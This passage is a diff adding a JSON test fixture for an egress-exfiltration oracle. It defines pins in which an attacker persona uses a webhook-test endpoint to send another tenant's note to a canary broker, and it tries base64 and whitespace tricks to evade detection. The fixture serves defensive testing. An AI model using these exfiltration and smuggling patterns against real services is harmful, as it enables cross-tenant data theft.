@@ -1,0 +1,2086 @@
+{
+  "id": "r305-oracle-shape-d2-r2-hex-preprobe-cred-wire-fp",
+  "side": "fp",
+  "archetype": "r3-05-egress-exfil",
+  "description": "Independent R3-05 rejecting FP bypass pins for ORACLE-SHAPE-D2 egress_exfil (r2): raw-bytes base64 encoding of pure-hex watched secrets and tokens, sub-16-byte / sub-32-hex secrets below plane-decode floor, trailing-space token exclusivity evasion, post-probe control callback timing, duplicate JSON key in raw wire with pre-parsed requestBody, mismatched or one-sided credential headers and repeated header names between control and probe, and whitespace-padded echo digest on control hit.",
+  "covers": {
+    "files": [
+      "src/server/kernel/oracles/egress-exfil.ts"
+    ],
+    "classes": [
+      "ssrf",
+      "blind_oob"
+    ]
+  },
+  "canonicalLabel": {
+    "cwe": "CWE-200",
+    "category": "ssrf",
+    "title": "ORACLE-SHAPE-D2 R3-05 r2: raw-bytes hex smuggling, post-probe control hit, credential/wire mismatch reject",
+    "impact": "Non-vulnerable for the claim: raw-bytes base64 hex encoding, short/untrimmed secrets, post-probe control callbacks, duplicate-key wire bodies, mismatched credentials, and whitespace-padded control echo digests fail closed.",
+    "claimedImpact": "confidentiality",
+    "claimedBoundary": "tenant",
+    "vulnClass": "ssrf"
+  },
+  "freeTextLabel": {
+    "title": "ORACLE-SHAPE-D2 R3-05 r2: raw-bytes hex smuggling, post-probe control hit, credential/wire mismatch reject"
+  },
+  "paths": {
+    "replay": true,
+    "floorReceipt": false,
+    "evaluateClaims": false,
+    "composite": false,
+    "floorInjectionRecipe": false,
+    "proofReceipt": true
+  },
+  "expected": {
+    "confirmed": false
+  },
+  "proofReceipt": {
+    "vulnClass": "egress_exfil",
+    "claimedDelta": "principal_b watched secret egressed to the canary broker.",
+    "targetMethod": "POST",
+    "targetPathAndQuery": "/api/webhooks/test"
+  },
+  "personas": [
+    {
+      "handle": "alice",
+      "roleLabel": "member (tenant-a)",
+      "role": "member",
+      "tenant": "tenant-a",
+      "auth": "cookie",
+      "headerName": "cookie",
+      "headerValue": "sid=parity-egress-alice"
+    },
+    {
+      "handle": "bob",
+      "roleLabel": "member (tenant-b)",
+      "role": "member",
+      "tenant": "tenant-b",
+      "auth": "cookie",
+      "headerName": "cookie",
+      "headerValue": "sid=parity-egress-bob"
+    }
+  ],
+  "exchanges": [
+    {
+      "id": "control",
+      "arm": "control",
+      "role": "control",
+      "method": "POST",
+      "pathAndQuery": "/api/webhooks/test",
+      "persona": "alice",
+      "status": 202,
+      "mediaType": "application/json",
+      "responseHeaders": {
+        "content-type": "application/json"
+      },
+      "body": "{\"queued\":true}"
+    },
+    {
+      "id": "probe",
+      "arm": "probe",
+      "role": "probe",
+      "method": "POST",
+      "pathAndQuery": "/api/webhooks/test",
+      "persona": "alice",
+      "status": 202,
+      "mediaType": "application/json",
+      "responseHeaders": {
+        "content-type": "application/json"
+      },
+      "body": "{\"queued\":true}"
+    }
+  ],
+  "replaySpec": {
+    "assertionsJq": "{ controlPassed: (.steps.control.status == 202), confirmed: false, observed: .steps.probe.status, expected: \"an attested broker echo of a principal_b watched secret after a pre-probe silent control twin\" }"
+  },
+  "egressExfilPins": [
+    {
+      "id": "clean-twin-authenticated-preprobe-control",
+      "expected": {
+        "confirmed": true,
+        "kind": "egress_exfil"
+      },
+      "input": {
+        "runId": "run-egress-d2-r305-r2",
+        "attackerActorId": "alice",
+        "victimActorId": "bob",
+        "attackerTenant": "tenant-a",
+        "victimTenant": "tenant-b",
+        "mints": [
+          {
+            "owner": "principal_b",
+            "plaintext": "kovo_tc5e0b7c41d29a86f3e17b04c9a2d6853f"
+          },
+          {
+            "owner": "principal_a",
+            "plaintext": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+          }
+        ],
+        "transcript": [
+          {
+            "exchangeId": "setup-b",
+            "actorId": "bob",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/notes",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "title": "b",
+                "body": "kovo_tc5e0b7c41d29a86f3e17b04c9a2d6853f"
+              }
+            },
+            "startedAt": 1000,
+            "endedAt": 1010,
+            "wire": "POST /api/notes\r\ncontent-type: application/json\r\n\r\n{\"title\":\"b\",\"body\":\"kovo_tc5e0b7c41d29a86f3e17b04c9a2d6853f\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"id\":\"note-b\"}"
+          },
+          {
+            "exchangeId": "setup-a",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/notes",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "title": "a",
+                "body": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+              }
+            },
+            "startedAt": 1100,
+            "endedAt": 1110,
+            "wire": "POST /api/notes\r\ncontent-type: application/json\r\n\r\n{\"title\":\"a\",\"body\":\"kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"id\":\"note-a\"}"
+          },
+          {
+            "exchangeId": "control",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/webhooks/test",
+              "requestHeaders": {
+                "content-type": "application/json",
+                "cookie": "sid=parity-egress-alice"
+              },
+              "requestBody": {
+                "noteId": "note-a",
+                "url": "http://broker.parity.test/c/egx2b6d04e8f1a37c95"
+              }
+            },
+            "startedAt": 2000,
+            "endedAt": 2010,
+            "wire": "POST /api/webhooks/test\r\ncontent-type: application/json\r\n\r\n{\"noteId\":\"note-a\",\"url\":\"http://broker.parity.test/c/egx2b6d04e8f1a37c95\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"queued\":true}"
+          },
+          {
+            "exchangeId": "probe",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/webhooks/test",
+              "requestHeaders": {
+                "content-type": "application/json",
+                "cookie": "sid=parity-egress-alice"
+              },
+              "requestBody": {
+                "noteId": "note-b",
+                "url": "http://broker.parity.test/c/egx7f3a91c2d4b86e05"
+              }
+            },
+            "startedAt": 3000,
+            "endedAt": 3010,
+            "wire": "POST /api/webhooks/test\r\ncontent-type: application/json\r\n\r\n{\"noteId\":\"note-b\",\"url\":\"http://broker.parity.test/c/egx7f3a91c2d4b86e05\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"queued\":true}"
+          }
+        ],
+        "probe": {
+          "exchangeId": "probe",
+          "token": "egx7f3a91c2d4b86e05"
+        },
+        "control": {
+          "exchangeId": "control",
+          "token": "egx2b6d04e8f1a37c95"
+        },
+        "hits": [
+          {
+            "token": "egx2b6d04e8f1a37c95",
+            "tokenRunId": "run-egress-d2-r305-r2",
+            "hmacVerified": true,
+            "receivedAtMs": 2005,
+            "echoes": [
+              {
+                "secretKind": "principal_a_note",
+                "secretSha256": "e14c717fdb5a0bcb988be148dfdb0d736cc5b0360837139aa297edcc13eeefdc"
+              }
+            ]
+          },
+          {
+            "token": "egx7f3a91c2d4b86e05",
+            "tokenRunId": "run-egress-d2-r305-r2",
+            "hmacVerified": true,
+            "receivedAtMs": 3005,
+            "echoes": [
+              {
+                "secretKind": "principal_b_canary",
+                "secretSha256": "fbfdbed39323ac8a13ec166462a25dff660283844ff7c6802aaa0bddd976dd50"
+              }
+            ]
+          }
+        ],
+        "observedUntilMs": 5000
+      }
+    },
+    {
+      "id": "clean-twin-32char-hex-secret-unexposed",
+      "expected": {
+        "confirmed": true,
+        "kind": "egress_exfil"
+      },
+      "input": {
+        "runId": "run-egress-d2-r305-r2",
+        "attackerActorId": "alice",
+        "victimActorId": "bob",
+        "attackerTenant": "tenant-a",
+        "victimTenant": "tenant-b",
+        "mints": [
+          {
+            "owner": "principal_b",
+            "plaintext": "5e0b7c41d29a86f3e17b04c9a2d6853f"
+          },
+          {
+            "owner": "principal_a",
+            "plaintext": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+          }
+        ],
+        "transcript": [
+          {
+            "exchangeId": "setup-b",
+            "actorId": "bob",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/notes",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "title": "b",
+                "body": "5e0b7c41d29a86f3e17b04c9a2d6853f"
+              }
+            },
+            "startedAt": 1000,
+            "endedAt": 1010,
+            "wire": "POST /api/notes\r\ncontent-type: application/json\r\n\r\n{\"title\":\"b\",\"body\":\"5e0b7c41d29a86f3e17b04c9a2d6853f\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"id\":\"note-b\"}"
+          },
+          {
+            "exchangeId": "setup-a",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/notes",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "title": "a",
+                "body": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+              }
+            },
+            "startedAt": 1100,
+            "endedAt": 1110,
+            "wire": "POST /api/notes\r\ncontent-type: application/json\r\n\r\n{\"title\":\"a\",\"body\":\"kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"id\":\"note-a\"}"
+          },
+          {
+            "exchangeId": "control",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/webhooks/test",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "noteId": "note-a",
+                "url": "http://broker.parity.test/c/egx2b6d04e8f1a37c95"
+              }
+            },
+            "startedAt": 2000,
+            "endedAt": 2010,
+            "wire": "POST /api/webhooks/test\r\ncontent-type: application/json\r\n\r\n{\"noteId\":\"note-a\",\"url\":\"http://broker.parity.test/c/egx2b6d04e8f1a37c95\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"queued\":true}"
+          },
+          {
+            "exchangeId": "probe",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/webhooks/test",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "noteId": "note-b",
+                "url": "http://broker.parity.test/c/egx7f3a91c2d4b86e05"
+              }
+            },
+            "startedAt": 3000,
+            "endedAt": 3010,
+            "wire": "POST /api/webhooks/test\r\ncontent-type: application/json\r\n\r\n{\"noteId\":\"note-b\",\"url\":\"http://broker.parity.test/c/egx7f3a91c2d4b86e05\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"queued\":true}"
+          }
+        ],
+        "probe": {
+          "exchangeId": "probe",
+          "token": "egx7f3a91c2d4b86e05"
+        },
+        "control": {
+          "exchangeId": "control",
+          "token": "egx2b6d04e8f1a37c95"
+        },
+        "hits": [
+          {
+            "token": "egx2b6d04e8f1a37c95",
+            "tokenRunId": "run-egress-d2-r305-r2",
+            "hmacVerified": true,
+            "receivedAtMs": 2005,
+            "echoes": [
+              {
+                "secretKind": "principal_a_note",
+                "secretSha256": "e14c717fdb5a0bcb988be148dfdb0d736cc5b0360837139aa297edcc13eeefdc"
+              }
+            ]
+          },
+          {
+            "token": "egx7f3a91c2d4b86e05",
+            "tokenRunId": "run-egress-d2-r305-r2",
+            "hmacVerified": true,
+            "receivedAtMs": 3005,
+            "echoes": [
+              {
+                "secretKind": "principal_b_canary",
+                "secretSha256": "152444d216716510e75dff76c31b219e7f16648187127f59fd4931b2cedffa86"
+              }
+            ]
+          }
+        ],
+        "observedUntilMs": 5000
+      }
+    },
+    {
+      "id": "raw-bytes-base64-hex-secret-in-probe",
+      "expected": {
+        "confirmed": false,
+        "code": "egress_exfil_secret_public"
+      },
+      "input": {
+        "runId": "run-egress-d2-r305-r2",
+        "attackerActorId": "alice",
+        "victimActorId": "bob",
+        "attackerTenant": "tenant-a",
+        "victimTenant": "tenant-b",
+        "mints": [
+          {
+            "owner": "principal_b",
+            "plaintext": "5e0b7c41d29a86f3e17b04c9a2d6853f"
+          },
+          {
+            "owner": "principal_a",
+            "plaintext": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+          }
+        ],
+        "transcript": [
+          {
+            "exchangeId": "setup-b",
+            "actorId": "bob",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/notes",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "title": "b",
+                "body": "5e0b7c41d29a86f3e17b04c9a2d6853f"
+              }
+            },
+            "startedAt": 1000,
+            "endedAt": 1010,
+            "wire": "POST /api/notes\r\ncontent-type: application/json\r\n\r\n{\"title\":\"b\",\"body\":\"5e0b7c41d29a86f3e17b04c9a2d6853f\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"id\":\"note-b\"}"
+          },
+          {
+            "exchangeId": "setup-a",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/notes",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "title": "a",
+                "body": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+              }
+            },
+            "startedAt": 1100,
+            "endedAt": 1110,
+            "wire": "POST /api/notes\r\ncontent-type: application/json\r\n\r\n{\"title\":\"a\",\"body\":\"kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"id\":\"note-a\"}"
+          },
+          {
+            "exchangeId": "control",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/webhooks/test",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "noteId": "note-a",
+                "url": "http://broker.parity.test/c/egx2b6d04e8f1a37c95"
+              }
+            },
+            "startedAt": 2000,
+            "endedAt": 2010,
+            "wire": "POST /api/webhooks/test\r\ncontent-type: application/json\r\n\r\n{\"noteId\":\"note-a\",\"url\":\"http://broker.parity.test/c/egx2b6d04e8f1a37c95\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"queued\":true}"
+          },
+          {
+            "exchangeId": "probe",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/webhooks/test",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "noteId": "note-b",
+                "url": "http://broker.parity.test/c/egx7f3a91c2d4b86e05",
+                "blob": "Xgt8QdKahvPhewTJotaFPw=="
+              }
+            },
+            "startedAt": 3000,
+            "endedAt": 3010,
+            "wire": "POST /api/webhooks/test\r\ncontent-type: application/json\r\n\r\n{\"noteId\":\"note-b\",\"url\":\"http://broker.parity.test/c/egx7f3a91c2d4b86e05\",\"blob\":\"Xgt8QdKahvPhewTJotaFPw==\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"queued\":true}"
+          }
+        ],
+        "probe": {
+          "exchangeId": "probe",
+          "token": "egx7f3a91c2d4b86e05"
+        },
+        "control": {
+          "exchangeId": "control",
+          "token": "egx2b6d04e8f1a37c95"
+        },
+        "hits": [
+          {
+            "token": "egx2b6d04e8f1a37c95",
+            "tokenRunId": "run-egress-d2-r305-r2",
+            "hmacVerified": true,
+            "receivedAtMs": 2005,
+            "echoes": [
+              {
+                "secretKind": "principal_a_note",
+                "secretSha256": "e14c717fdb5a0bcb988be148dfdb0d736cc5b0360837139aa297edcc13eeefdc"
+              }
+            ]
+          },
+          {
+            "token": "egx7f3a91c2d4b86e05",
+            "tokenRunId": "run-egress-d2-r305-r2",
+            "hmacVerified": true,
+            "receivedAtMs": 3005,
+            "echoes": [
+              {
+                "secretKind": "principal_b_canary",
+                "secretSha256": "152444d216716510e75dff76c31b219e7f16648187127f59fd4931b2cedffa86"
+              }
+            ]
+          }
+        ],
+        "observedUntilMs": 5000
+      }
+    },
+    {
+      "id": "raw-bytes-base64-hex-token-in-setup",
+      "expected": {
+        "confirmed": false,
+        "code": "egress_exfil_malformed_input"
+      },
+      "input": {
+        "runId": "run-egress-d2-r305-r2",
+        "attackerActorId": "alice",
+        "victimActorId": "bob",
+        "attackerTenant": "tenant-a",
+        "victimTenant": "tenant-b",
+        "mints": [
+          {
+            "owner": "principal_b",
+            "plaintext": "kovo_tc5e0b7c41d29a86f3e17b04c9a2d6853f"
+          },
+          {
+            "owner": "principal_a",
+            "plaintext": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+          }
+        ],
+        "transcript": [
+          {
+            "exchangeId": "setup-b",
+            "actorId": "bob",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/notes",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "title": "b",
+                "body": "kovo_tc5e0b7c41d29a86f3e17b04c9a2d6853f",
+                "hint": "fzqRwtS4bgWaTB6LPW8gSg=="
+              }
+            },
+            "startedAt": 1000,
+            "endedAt": 1010,
+            "wire": "POST /api/notes\r\ncontent-type: application/json\r\n\r\n{\"title\":\"b\",\"body\":\"kovo_tc5e0b7c41d29a86f3e17b04c9a2d6853f\",\"hint\":\"fzqRwtS4bgWaTB6LPW8gSg==\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"id\":\"note-b\"}"
+          },
+          {
+            "exchangeId": "setup-a",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/notes",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "title": "a",
+                "body": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+              }
+            },
+            "startedAt": 1100,
+            "endedAt": 1110,
+            "wire": "POST /api/notes\r\ncontent-type: application/json\r\n\r\n{\"title\":\"a\",\"body\":\"kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"id\":\"note-a\"}"
+          },
+          {
+            "exchangeId": "control",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/webhooks/test",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "noteId": "note-a",
+                "url": "http://broker.parity.test/c/egx2b6d04e8f1a37c95"
+              }
+            },
+            "startedAt": 2000,
+            "endedAt": 2010,
+            "wire": "POST /api/webhooks/test\r\ncontent-type: application/json\r\n\r\n{\"noteId\":\"note-a\",\"url\":\"http://broker.parity.test/c/egx2b6d04e8f1a37c95\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"queued\":true}"
+          },
+          {
+            "exchangeId": "probe",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/webhooks/test",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "noteId": "note-b",
+                "url": "http://broker.parity.test/c/7f3a91c2d4b86e059a4c1e8b3d6f204a"
+              }
+            },
+            "startedAt": 3000,
+            "endedAt": 3010,
+            "wire": "POST /api/webhooks/test\r\ncontent-type: application/json\r\n\r\n{\"noteId\":\"note-b\",\"url\":\"http://broker.parity.test/c/7f3a91c2d4b86e059a4c1e8b3d6f204a\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"queued\":true}"
+          }
+        ],
+        "probe": {
+          "exchangeId": "probe",
+          "token": "7f3a91c2d4b86e059a4c1e8b3d6f204a"
+        },
+        "control": {
+          "exchangeId": "control",
+          "token": "egx2b6d04e8f1a37c95"
+        },
+        "hits": [
+          {
+            "token": "egx2b6d04e8f1a37c95",
+            "tokenRunId": "run-egress-d2-r305-r2",
+            "hmacVerified": true,
+            "receivedAtMs": 2005,
+            "echoes": [
+              {
+                "secretKind": "principal_a_note",
+                "secretSha256": "e14c717fdb5a0bcb988be148dfdb0d736cc5b0360837139aa297edcc13eeefdc"
+              }
+            ]
+          },
+          {
+            "token": "7f3a91c2d4b86e059a4c1e8b3d6f204a",
+            "tokenRunId": "run-egress-d2-r305-r2",
+            "hmacVerified": true,
+            "receivedAtMs": 3005,
+            "echoes": [
+              {
+                "secretKind": "principal_b_canary",
+                "secretSha256": "fbfdbed39323ac8a13ec166462a25dff660283844ff7c6802aaa0bddd976dd50"
+              }
+            ]
+          }
+        ],
+        "observedUntilMs": 5000
+      }
+    },
+    {
+      "id": "short-secret-below-decode-floor",
+      "expected": {
+        "confirmed": false,
+        "code": "egress_exfil_malformed_input"
+      },
+      "input": {
+        "runId": "run-egress-d2-r305-r2",
+        "attackerActorId": "alice",
+        "victimActorId": "bob",
+        "attackerTenant": "tenant-a",
+        "victimTenant": "tenant-b",
+        "mints": [
+          {
+            "owner": "principal_b",
+            "plaintext": "kovo_sec_123"
+          },
+          {
+            "owner": "principal_a",
+            "plaintext": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+          }
+        ],
+        "transcript": [
+          {
+            "exchangeId": "setup-b",
+            "actorId": "bob",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/notes",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "title": "b",
+                "body": "kovo_sec_123"
+              }
+            },
+            "startedAt": 1000,
+            "endedAt": 1010,
+            "wire": "POST /api/notes\r\ncontent-type: application/json\r\n\r\n{\"title\":\"b\",\"body\":\"kovo_sec_123\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"id\":\"note-b\"}"
+          },
+          {
+            "exchangeId": "setup-a",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/notes",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "title": "a",
+                "body": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+              }
+            },
+            "startedAt": 1100,
+            "endedAt": 1110,
+            "wire": "POST /api/notes\r\ncontent-type: application/json\r\n\r\n{\"title\":\"a\",\"body\":\"kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"id\":\"note-a\"}"
+          },
+          {
+            "exchangeId": "control",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/webhooks/test",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "noteId": "note-a",
+                "url": "http://broker.parity.test/c/egx2b6d04e8f1a37c95"
+              }
+            },
+            "startedAt": 2000,
+            "endedAt": 2010,
+            "wire": "POST /api/webhooks/test\r\ncontent-type: application/json\r\n\r\n{\"noteId\":\"note-a\",\"url\":\"http://broker.parity.test/c/egx2b6d04e8f1a37c95\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"queued\":true}"
+          },
+          {
+            "exchangeId": "probe",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/webhooks/test",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "noteId": "note-b",
+                "url": "http://broker.parity.test/c/egx7f3a91c2d4b86e05",
+                "blob": "a292b19zZWNfMTIz"
+              }
+            },
+            "startedAt": 3000,
+            "endedAt": 3010,
+            "wire": "POST /api/webhooks/test\r\ncontent-type: application/json\r\n\r\n{\"noteId\":\"note-b\",\"url\":\"http://broker.parity.test/c/egx7f3a91c2d4b86e05\",\"blob\":\"a292b19zZWNfMTIz\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"queued\":true}"
+          }
+        ],
+        "probe": {
+          "exchangeId": "probe",
+          "token": "egx7f3a91c2d4b86e05"
+        },
+        "control": {
+          "exchangeId": "control",
+          "token": "egx2b6d04e8f1a37c95"
+        },
+        "hits": [
+          {
+            "token": "egx2b6d04e8f1a37c95",
+            "tokenRunId": "run-egress-d2-r305-r2",
+            "hmacVerified": true,
+            "receivedAtMs": 2005,
+            "echoes": [
+              {
+                "secretKind": "principal_a_note",
+                "secretSha256": "e14c717fdb5a0bcb988be148dfdb0d736cc5b0360837139aa297edcc13eeefdc"
+              }
+            ]
+          },
+          {
+            "token": "egx7f3a91c2d4b86e05",
+            "tokenRunId": "run-egress-d2-r305-r2",
+            "hmacVerified": true,
+            "receivedAtMs": 3005,
+            "echoes": [
+              {
+                "secretKind": "principal_b_canary",
+                "secretSha256": "9db475c665c5c54c3279e6fc18198ba07d383d6dba3d93a0b04dc40614f00ed2"
+              }
+            ]
+          }
+        ],
+        "observedUntilMs": 5000
+      }
+    },
+    {
+      "id": "short-pure-hex-secret-below-32-chars",
+      "expected": {
+        "confirmed": false,
+        "code": "egress_exfil_malformed_input"
+      },
+      "input": {
+        "runId": "run-egress-d2-r305-r2",
+        "attackerActorId": "alice",
+        "victimActorId": "bob",
+        "attackerTenant": "tenant-a",
+        "victimTenant": "tenant-b",
+        "mints": [
+          {
+            "owner": "principal_b",
+            "plaintext": "5e0b7c41d29a86f3e17b"
+          },
+          {
+            "owner": "principal_a",
+            "plaintext": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+          }
+        ],
+        "transcript": [
+          {
+            "exchangeId": "setup-b",
+            "actorId": "bob",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/notes",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "title": "b",
+                "body": "5e0b7c41d29a86f3e17b"
+              }
+            },
+            "startedAt": 1000,
+            "endedAt": 1010,
+            "wire": "POST /api/notes\r\ncontent-type: application/json\r\n\r\n{\"title\":\"b\",\"body\":\"5e0b7c41d29a86f3e17b\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"id\":\"note-b\"}"
+          },
+          {
+            "exchangeId": "setup-a",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/notes",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "title": "a",
+                "body": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+              }
+            },
+            "startedAt": 1100,
+            "endedAt": 1110,
+            "wire": "POST /api/notes\r\ncontent-type: application/json\r\n\r\n{\"title\":\"a\",\"body\":\"kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"id\":\"note-a\"}"
+          },
+          {
+            "exchangeId": "control",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/webhooks/test",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "noteId": "note-a",
+                "url": "http://broker.parity.test/c/egx2b6d04e8f1a37c95"
+              }
+            },
+            "startedAt": 2000,
+            "endedAt": 2010,
+            "wire": "POST /api/webhooks/test\r\ncontent-type: application/json\r\n\r\n{\"noteId\":\"note-a\",\"url\":\"http://broker.parity.test/c/egx2b6d04e8f1a37c95\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"queued\":true}"
+          },
+          {
+            "exchangeId": "probe",
+            "actorId": "alice",
+            "request": {
+              "origin": "http://app.parity.test",
+              "method": "POST",
+              "pathAndQuery": "/api/webhooks/test",
+              "requestHeaders": {
+                "content-type": "application/json"
+              },
+              "requestBody": {
+                "noteId": "note-b",
+                "url": "http://broker.parity.test/c/egx7f3a91c2d4b86e05"
+              }
+            },
+            "startedAt": 3000,
+            "endedAt": 3010,
+            "wire": "POST /api/webhooks/test\r\ncontent-type: application/json\r\n\r\n{\"noteId\":\"note-b\",\"url\":\"http://broker.parity.test/c/egx7f3a91c2d4b86e05\"}",
+            "reply": "content-type: application/json\r\n\r\n{\"queued\":true}"
+          }
+        ],
+        "probe": {
+          "exchangeId": "probe",
+          "token": "egx7f3a91c2d4b86e05"
+        },
+        "control": {
+          "exchangeId": "control",
+          "token": "egx2b6d04e8f1a37c95"
+        },
+        "hits": [
+          {
+            "token": "egx2b6d04e8f1a37c95",
+            "tokenRunId": "run-egress-d2-r305-r2",
+            "hmacVerified": true,
+            "receivedAtMs": 2005,
+            "echoes": [
+              {
+                "secretKind": "principal_a_note",
+                "secretSha256": "e14c717fdb5a0bcb988be148dfdb0d736cc5b0360837139aa297edcc13eeefdc"
+              }
+            ]
+          },
+          {
+            "token": "egx7f3a91c2d4b86e05",
+            "tokenRunId": "run-egress-d2-r305-r2",
+            "hmacVerified": true,
+            "receivedAtMs": 3005,
+            "echoes": [
+              {
+                "secretKind": "principal_b_canary",
+                "secretSha256": "d5288a623169350a86ffa34a352d1c5badce252f27f2f6f51c2d4638dc139141"
+              }
+            ]
+          }
+        ],
+        "observedUntilMs": 5000
+      }
+    },
+    {
+      "id": "trailing-space-probe-token-exclusivity-evasion",
+      "expected": {
+        "confirmed": false,
+        "code": "egress_exfil_malformed_input"
+      },
+      "input": {
+        "runId": "run-egress-d2-r305-r2",
+        "attackerActorId": "alice",
+        "victimActorId": "bob",
+        "attackerTenant": "tenant-a",
+        "victimTenant": "tenant-b",
+        "mints": [
+          {
+            "owner": "principal_b",
+            "plaintext": "kovo_tc5e0b7c41d29a86f3e17b04c9a2d6853f"
+          },
+          {
+            "owner": "principal_a",
+            "plaintext": "kovo_tc9c3d18e6a07f42b5d81e6c09b7a43f2e"
+          }
+        ],
+        "transcript": [
+          {
+            "exchangeId": "setup-b",
+            "actorId": "bob",
+            "request": {
